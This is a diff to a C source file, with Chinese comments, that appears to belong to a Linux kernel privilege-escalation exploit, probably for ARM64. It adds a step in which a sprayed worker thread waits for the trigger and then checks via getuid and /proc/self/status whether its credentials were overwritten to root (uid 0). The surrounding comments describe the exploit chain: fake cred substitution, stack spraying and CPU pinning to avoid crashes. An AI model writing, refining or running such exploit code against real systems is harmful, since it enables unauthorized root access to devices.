@@ -2958,6 +2958,7 @@ static volatile int g_w_spin_go, g_w_spin_done;
  * 动机：A579 实测链在写之后挂死，若由 main 触发，main 永远回不到用户态 ⇒ getuid 取证跑不到。
  * 由 trig 线程触发后，main 只需等一小会儿就能读自己的 cred（我们已把 main 的 task->cred 改成假 cred）。 */
 static volatile int g_trig_go;
+static volatile int g_verify_go;   /* ★A586: main 触发完成后通知 W 自己取证 */
 static volatile int g_trig_ret = -777, g_trig_errno, g_trig_done;
 /* ★A583: 官方缓解 —— 盖章线程与触发线程绑到不同 CPU，且盖章后只做用户态自旋 */
 
@@ -3325,6 +3326,18 @@ static void *w_thr(void *a)
     stamp_waiter();
     if (getenv("G12_STAMP_FX1") || getenv("G12_STAMP_FX4") || getenv("G12_CLEAN1")) {   /* ★A460: CLEAN1 也必须喷涂后纯自旋，否则 pause() 的调度器帧会覆盖喷涂区 */
         g_w_stamped = 1; __sync_synchronize();
+        if (getenv("G12_W_VERIFY")) {   /* ★A586: 等 main 触发完成后，由 W 自己读 uid（链围绕 W 的 task） */
+            while (!g_verify_go) __asm__ __volatile__("yield" ::: "memory");
+            { int _uf = (int)syscall(SYS_getuid);
+              char _bf[96]; snprintf(_bf, sizeof _bf, "w-verify getuid=%d (0=SUCCESS)", _uf); mark(_bf); }
+            { char _pf[64], _bb[256]; int _fd, _n2;
+              snprintf(_pf, sizeof _pf, "/proc/%d/status", (int)getpid());
+              _fd = open(_pf, O_RDONLY); _n2 = 0;
+              if (_fd >= 0) { _n2 = (int)read(_fd, _bb, sizeof _bb - 1); close(_fd); }
+              if (_n2 > 0) { char *_u; _bb[_n2] = 0;
+                  _u = strstr(_bb, "Uid:");
+                  if (_u) { char *_nl = strchr(_u, '\n'); if (_nl) *_nl = 0; mark(_u); } } }
+        }
         for (;;) __asm__ __volatile__("yield" ::: "memory"); }
     /* A259: **stamp 之后绝不能有任何 syscall**（mark=open/write/fsync 会覆盖刚涂的栈区）
      * 需要看返回值时显式开 G12_STAMP_MARK=1（仅调试，会破坏喷涂） */
@@ -3831,6 +3844,7 @@ static int run_stage(uint64_t pc, uint64_t right)
             mark("trig-thread-start");
             __sync_synchronize(); g_trig_go = 1;
             { int _w9; for (_w9 = 0; _w9 < 200000 && !g_trig_done; _w9++) __asm__ __volatile__("yield" ::: "memory"); }
+            __sync_synchronize(); g_verify_go = 1;   /* ★A586: 放行 W 自己取证 */
             { char _bt[96]; snprintf(_bt, sizeof _bt, "trig-ret=%d errno=%d done=%d",
                 g_trig_ret, g_trig_errno, g_trig_done); mark(_bt); }
             /* ★A585: 毫秒级连续取证 —— 第一次 getuid 立刻落盘，命中 0 立刻落盘 */
